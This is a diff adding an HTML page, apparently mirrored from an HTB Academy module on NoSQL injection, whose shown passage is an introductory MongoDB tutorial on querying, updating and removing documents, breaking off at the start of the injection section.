@@ -1,0 +1,1206 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Introduction to NoSQL Injection · HTB Academy Library</title>
+<meta name="description" content="Many applications rely on databases to store data, such as passwords, email addresses, or comments. The most popular database engines are relational (e.g. Oracle and MySQL). However, over the past decade, non relational…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Introduction to NoSQL Injection</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Introduction to NoSQL Injection</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=senior-web-penetration-tester">Senior Web Penetration Tester</a><a class="badge cat-offensive" href="../../modules/?category=offensive">Offensive</a></div>
+    <h1>Introduction to NoSQL Injection</h1>
+    <p class="module-summary">Many applications rely on databases to store data, such as passwords, email addresses, or comments. The most popular database engines are relational (e.g. Oracle and MySQL). However, over the past decade, non relational…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>12 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±38 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>28 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>8.257 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="introduction-to-nosql-injection" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/introduction-to-nosql-injection.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to NoSQL<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-1-h2-1" class="anchored">Background</h2>
+<p>Many applications rely on databases to store data, such as passwords, email addresses, or comments. The most popular database engines are <code>relational</code> (e.g. <a href="https://www.oracle.com/database/" target="_blank" rel="noopener noreferrer">Oracle</a> and <a href="https://www.mysql.com/" target="_blank" rel="noopener noreferrer">MySQL</a>). However, over the past decade, <code>non-relational</code> databases, also known as <code>NoSQL</code> databases, have become increasingly more common, with <code>MongoDB</code> now being the <a href="https://db-engines.com/en/ranking" target="_blank" rel="noopener noreferrer">5th most used</a> database engine (as of November 2022).</p>
+<p>There are four main types of <code>NoSQL</code> databases, and unlike <code>relational</code> databases, which all store data similarly in <code>tables</code>, <code>rows</code>, and <code>columns</code>, the way <code>NoSQL</code> databases store data varies significantly across the different categories and implementations.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Type</th>
+<th>Description</th>
+<th>Top 3 Engines (as of November 2022)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Document-Oriented Database</td>
+<td>Stores data in <code>documents</code> which contain pairs of <code>fields</code> and <code>values</code>. These documents are typically encoded in formats such as <code>JSON</code> or <code>XML</code>.</td>
+<td><a href="https://www.mongodb.com/" target="_blank" rel="noopener noreferrer">MongoDB</a>, <a href="https://aws.amazon.com/dynamodb/" target="_blank" rel="noopener noreferrer">Amazon DynamoDB</a>, <a href="https://firebase.google.com/products/firestore/" target="_blank" rel="noopener noreferrer">Google Firebase - Cloud Firestore</a></td>
+</tr>
+<tr>
+<td>Key-Value Database</td>
+<td>A data structure that stores data in <code>key:value</code> pairs, also known as a <code>dictionary</code>.</td>
+<td><a href="https://redis.io/" target="_blank" rel="noopener noreferrer">Redis</a>, <a href="https://aws.amazon.com/dynamodb/" target="_blank" rel="noopener noreferrer">Amazon DynamoDB</a>, <a href="https://azure.microsoft.com/en-us/products/cosmos-db/" target="_blank" rel="noopener noreferrer">Azure Cosmos DB</a></td>
+</tr>
+<tr>
+<td>Wide-Column Store</td>
+<td>Used for storing enormous amounts of data in <code>tables</code>, <code>rows</code>, and <code>columns</code> like a relational database, but with the ability to handle more ambiguous data types.</td>
+<td><a href="https://cassandra.apache.org/_/index.html" target="_blank" rel="noopener noreferrer">Apache Cassandra</a>, <a href="https://hbase.apache.org/" target="_blank" rel="noopener noreferrer">Apache HBase</a>, <a href="https://azure.microsoft.com/en-us/products/cosmos-db/" target="_blank" rel="noopener noreferrer">Azure Cosmos DB</a></td>
+</tr>
+<tr>
+<td>Graph Database</td>
+<td>Stores data in <code>nodes</code> and uses <code>edges</code> to define relationships.</td>
+<td><a href="https://neo4j.com/" target="_blank" rel="noopener noreferrer">Neo4j</a>, <a href="https://azure.microsoft.com/en-us/products/cosmos-db/" target="_blank" rel="noopener noreferrer">Azure Cosmos DB</a>, <a href="https://virtuoso.openlinksw.com/" target="_blank" rel="noopener noreferrer">Virtuoso</a></td>
+</tr>
+</tbody>
+</table></div><p>In this module, we will focus solely on <code>MongoDB</code>, as it is the most popular <code>NoSQL</code> database.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Introduction to MongoDB</h2>
+<p><code>MongoDB</code> is a <code>document-oriented</code> database, which means data is stored in <code>collections</code> of <code>documents</code> composed of <code>fields</code> and <code>values</code>. In <code>MongoDB</code>, these <code>documents</code> are encoded in <a href="https://bsonspec.org/" target="_blank" rel="noopener noreferrer">BSON</a> (Binary JSON). An example of a <code>document</code> that may be stored in a <code>MongoDB</code> database is:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">{
+  <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>),
+  <span class="hljs-attr">type</span>: <span class="hljs-string">'Granny Smith'</span>,
+  <span class="hljs-attr">price</span>: <span class="hljs-number">0.65</span>
+}
+</code></pre></div><p>Here we can see the document's <code>fields</code> (type, price) and their respective <code>values</code> ('Granny Smith', '0.65'). The field <code>_id</code> is reserved by MongoDB to act as a document's <code>primary key</code>, and it must be unique throughout the entire <code>collection</code>.</p>
+<h4>Connecting to MongoDB</h4>
+<p>We can use <code>mongosh</code> to interact with a MongoDB database from the command line by passing the connection string. Note that <code>27017/tcp</code> is the default port for MongoDB.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">mongosh mongodb://127.0.0.1:27017
+
+Current Mongosh Log ID: 636510136bfa115e590dae03
+Connecting to:          mongodb://127.0.0.1:27017/?directConnection=true&amp;serverSelectionTimeoutMS=2000&amp;appName=mongosh+1.6.0
+Using MongoDB:          6.0.2
+Using Mongosh:          1.6.0
+
+For mongosh info see: https://docs.mongodb.com/mongodb-shell/
+<span class="hljs-meta prompt_">
+test&gt;</span><span class="language-bash">
+</span></code></pre></div><p>We can check which databases exist like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">test&gt; show databases
+admin       <span class="hljs-number">72.00</span> <span class="hljs-title class_">KiB</span>
+config     <span class="hljs-number">108.00</span> <span class="hljs-title class_">KiB</span>
+local       <span class="hljs-number">40.00</span> <span class="hljs-title class_">KiB</span>
+</code></pre></div><h4>Creating a Database</h4>
+<p>MongoDB does not create a <code>database</code> until you first store data in that <code>database</code>. We can "switch" to a new <code>database</code> called <code>academy</code> by using the <code>use</code> command:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">test&gt; use academy
+switched to db academy
+academy&gt;
+</code></pre></div><p>We can list all collections in a database with <code>show collections</code>.</p>
+<h4>Inserting Data</h4>
+<p>Similarly to creating a database, MongoDB only creates a <code>collection</code> when you first insert a <code>document</code> into that <code>collection</code>. We can insert data into a <code>collection</code> in several ways.</p>
+<p>We can insert a <code>single</code> document into the <code>apples</code> collection like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">insertOne</span>(<span class="hljs-params">{type: <span class="hljs-string">"Granny Smith"</span>, price: <span class="hljs-number">0.65</span>}</span>)
+{
+  <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>,
+  <span class="hljs-attr">insertedId</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>)
+}
+</code></pre></div><p>And we can insert <code>multiple</code> documents into the <code>apples</code> collection like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">insertMany</span>(<span class="hljs-params">[{type: <span class="hljs-string">"Golden Delicious"</span>, price: <span class="hljs-number">0.79</span>}, {type: <span class="hljs-string">"Pink Lady"</span>, price: <span class="hljs-number">0.90</span>}]</span>)
+{
+  <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>,
+  <span class="hljs-attr">insertedIds</span>: {
+    <span class="hljs-string">'0'</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaea"</span>),
+    <span class="hljs-string">'1'</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaeb"</span>)
+  }
+}
+</code></pre></div><h4>Selecting Data</h4>
+<p>Let's say we wanted to check the price of <code>Granny Smith</code> apples. One way to do this is by specifying a document with fields and values we want to match:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">find</span>(<span class="hljs-params">{type: <span class="hljs-string">"Granny Smith"</span>}</span>)
+{
+  <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>),
+  <span class="hljs-attr">type</span>: <span class="hljs-string">'Granny Smith'</span>,
+  <span class="hljs-attr">price</span>: <span class="hljs-number">0.65</span>
+}
+</code></pre></div><p>Or perhaps we wanted to list all documents in the collection. We can do this by passing an empty document (since it is a subset of all documents):</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">find</span>({})
+[
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Granny Smith'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.65</span>
+  },
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaea"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Golden Delicious'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.79</span>
+  },
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaeb"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Pink Lady'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.90</span>
+  }
+]
+</code></pre></div><p>If we wanted to do more advanced queries, such as finding <code>all apples whose type starts with a 'G' and whose price is less than 0.70</code>, we would have to use a combination of <a href="https://www.mongodb.com/docs/manual/reference/operator/query/" target="_blank" rel="noopener noreferrer">query operators</a>. There are many <code>query operators</code> in MongoDB, but some of the most common are:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>Type</th>
+<th>Operator</th>
+<th>Description</th>
+<th>Example</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Comparison</td>
+<td><code>$eq</code></td>
+<td>Matches values which are <code>equal to</code> a specified value</td>
+<td><code>type: {$eq: "Pink Lady"}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$gt</code></td>
+<td>Matches values which are <code>greater than</code> a specified value</td>
+<td><code>price: {$gt: 0.30}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$gte</code></td>
+<td>Matches values which are <code>greater than or equal to</code> a specified value</td>
+<td><code>price: {$gte: 0.50}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$in</code></td>
+<td>Matches values which exist <code>in the specified array</code></td>
+<td><code>type: {$in: ["Granny Smith", "Pink Lady"]}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$lt</code></td>
+<td>Matches values which are <code>less than</code> a specified value</td>
+<td><code>price: {$lt: 0.60}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$lte</code></td>
+<td>Matches values which are <code>less than or equal to</code> a specified value</td>
+<td><code>price: {$lte: 0.75}</code></td>
+</tr>
+<tr>
+<td>Comparison</td>
+<td><code>$nin</code></td>
+<td>Matches values which are <code>not in the specified array</code></td>
+<td><code>type: {$nin: ["Golden Delicious", "Granny Smith"]}</code></td>
+</tr>
+<tr>
+<td>Logical</td>
+<td><code>$and</code></td>
+<td>Matches documents which <code>meet the conditions of both</code> specified queries</td>
+<td><code>$and: [{type: 'Granny Smith'}, {price: 0.65}]</code></td>
+</tr>
+<tr>
+<td>Logical</td>
+<td><code>$not</code></td>
+<td>Matches documents which <code>do not meet the conditions</code> of a specified query</td>
+<td><code>type: {$not: {$eq: "Granny Smith"}}</code></td>
+</tr>
+<tr>
+<td>Logical</td>
+<td><code>$nor</code></td>
+<td>Matches documents which <code>do not meet the conditions</code> of any of the specified queries</td>
+<td><code>$nor: [{type: 'Granny Smith'}, {price: 0.79}]</code></td>
+</tr>
+<tr>
+<td>Logical</td>
+<td><code>$or</code></td>
+<td>Matches documents which <code>meet the conditions of one</code> of the specified queries</td>
+<td><code>$or: [{type: 'Granny Smith'}, {price: 0.79}]</code></td>
+</tr>
+<tr>
+<td>Evaluation</td>
+<td><code>$mod</code></td>
+<td>Matches values which divided by a <code>specific divisor</code> have the <code>specified remainder</code></td>
+<td><code>price: {$mod: [4, 0]}</code></td>
+</tr>
+<tr>
+<td>Evaluation</td>
+<td><code>$regex</code></td>
+<td>Matches values which <code>match a specified RegEx</code></td>
+<td><code>type: {$regex: /^G.*/}</code></td>
+</tr>
+<tr>
+<td>Evaluation</td>
+<td><code>$where</code></td>
+<td>Matches documents which <a href="https://www.mongodb.com/docs/manual/reference/operator/query/where/" target="_blank" rel="noopener noreferrer">satisfy a JavaScript expression</a></td>
+<td><code>$where: 'this.type.length === 9'</code></td>
+</tr>
+</tbody>
+</table></div><p>Going back to the example from before, if we wanted to select <code>all apples whose type starts with a 'G' and whose price is less than 0.70</code>, we could do this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">$and</span>: [
+        {
+            <span class="hljs-attr">type</span>: {
+                <span class="hljs-attr">$regex</span>: <span class="hljs-regexp">/^G/</span>
+            }
+        },
+        {
+            <span class="hljs-attr">price</span>: {
+                <span class="hljs-attr">$lt</span>: <span class="hljs-number">0.70</span>
+            }
+        }
+    ]
+});
+[
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Granny Smith'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.65</span>
+  }
+]
+</code></pre></div><p>Alternatively, we could use the <code>$where</code> operator to get the same result:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">find</span>({<span class="hljs-attr">$where</span>: <span class="hljs-string">`this.type.startsWith('G') &amp;&amp; this.price &lt; 0.70`</span>});
+[
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"63651456d18bf6c01b8eeae9"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Granny Smith'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.65</span>
+  }
+]
+</code></pre></div><p>If we want to sort data from <code>find</code> queries, we can do so by appending the <a href="https://www.mongodb.com/docs/manual/reference/method/cursor.sort/" target="_blank" rel="noopener noreferrer">sort</a> function. For example, if we want to select the <code>top two apples sorted by price in descending order</code> we can do so like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">find</span>({}).<span class="hljs-title function_">sort</span>({<span class="hljs-attr">price</span>: -<span class="hljs-number">1</span>}).<span class="hljs-title function_">limit</span>(<span class="hljs-number">2</span>)
+[
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaeb"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Pink Lady'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.9</span>
+  },
+  {
+    <span class="hljs-attr">_id</span>: <span class="hljs-title class_">ObjectId</span>(<span class="hljs-string">"6365147cd18bf6c01b8eeaea"</span>),
+    <span class="hljs-attr">type</span>: <span class="hljs-string">'Golden Delicious'</span>,
+    <span class="hljs-attr">price</span>: <span class="hljs-number">0.79</span>
+  }
+]
+</code></pre></div><p>If we wanted to reverse the sort order, we would use <code>1 (Ascending)</code> instead of <code>-1 (Descending)</code>. Note the <code>.limit(2)</code> at the end, which allows us to set a limit on the number of results to be returned.</p>
+<h4>Updating Documents</h4>
+<p>Update operations take a <code>filter</code> and an <code>update</code> operation. The <code>filter</code> selects the documents we will update, and the <code>update</code> operation is carried out on those documents. Similar to the <code>query operators</code>, there are <a href="https://www.mongodb.com/docs/manual/reference/operator/update/#std-label-update-operators-processing-order" target="_blank" rel="noopener noreferrer">update operators</a> in MongoDB. The most commonly used update operator is <code>$set</code>, which updates the specified field's value.</p>
+<p>Imagine that the price for <code>Granny Smith</code> apples has risen from <code>0.65</code> to <code>1.99</code> due to inflation. To update the document, we would do this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">updateOne</span>(<span class="hljs-params">{type: <span class="hljs-string">"Granny Smith"</span>}, {$set: {price: <span class="hljs-number">1.99</span>}}</span>)
+{
+  <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>,
+  <span class="hljs-attr">insertedId</span>: <span class="hljs-literal">null</span>,
+  <span class="hljs-attr">matchedCount</span>: <span class="hljs-number">1</span>,
+  <span class="hljs-attr">modifiedCount</span>: <span class="hljs-number">1</span>,
+  <span class="hljs-attr">upsertedCount</span>: <span class="hljs-number">0</span>
+}
+</code></pre></div><p>If we want to increase the prices of all apples at the same time, we could use the <code>$inc</code> operator and do this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">updateMany</span>(<span class="hljs-params">{}, {$inc: {quantity: <span class="hljs-number">1</span>, <span class="hljs-string">"price"</span>: <span class="hljs-number">1</span>}}</span>)
+{
+  <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>,
+  <span class="hljs-attr">insertedId</span>: <span class="hljs-literal">null</span>,
+  <span class="hljs-attr">matchedCount</span>: <span class="hljs-number">3</span>,
+  <span class="hljs-attr">modifiedCount</span>: <span class="hljs-number">3</span>,
+  <span class="hljs-attr">upsertedCount</span>: <span class="hljs-number">0</span>
+}
+</code></pre></div><p>The <code>$set</code> operator allows us to update specific fields in an existing document, but if we want to completely replace the document, we can do that with <code>replaceOne</code> like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">replaceOne</span>(<span class="hljs-params">{type:<span class="hljs-string">'Pink Lady'</span>}, {name: <span class="hljs-string">'Pink Lady'</span>, price: <span class="hljs-number">0.99</span>, color: <span class="hljs-string">'Pink'</span>}</span>)
+{
+  <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>,
+  <span class="hljs-attr">insertedId</span>: <span class="hljs-literal">null</span>,
+  <span class="hljs-attr">matchedCount</span>: <span class="hljs-number">1</span>,
+  <span class="hljs-attr">modifiedCount</span>: <span class="hljs-number">1</span>,
+  <span class="hljs-attr">upsertedCount</span>: <span class="hljs-number">0</span>
+}
+</code></pre></div><h4>Removing Documents</h4>
+<p>Removing a document is very similar to selecting documents. We pass a query, and the matching documents are removed. Let's say we wanted to <code>remove apples whose prices are less than 0.80</code>:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">academy&gt; db.<span class="hljs-property">apples</span>.<span class="hljs-title function_">remove</span>(<span class="hljs-params">{price: {$lt: <span class="hljs-number">0.8</span>}}</span>)
+{ <span class="hljs-attr">acknowledged</span>: <span class="hljs-literal">true</span>, <span class="hljs-attr">deletedCount</span>: <span class="hljs-number">2</span> }
+</code></pre></div><h2 id="section-1-h2-3" class="anchored">Conclusion</h2>
+<p>By now, you should have a basic understanding of NoSQL databases and how to use MongoDB. The following section will cover some fundamentals of NoSQL injection attacks.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: To connect to the exercise, use the command <code>mongosh mongodb://SERVER_IP:PORT</code> with the IP and PORT provided with the question.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Introduction to NoSQL Injection<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
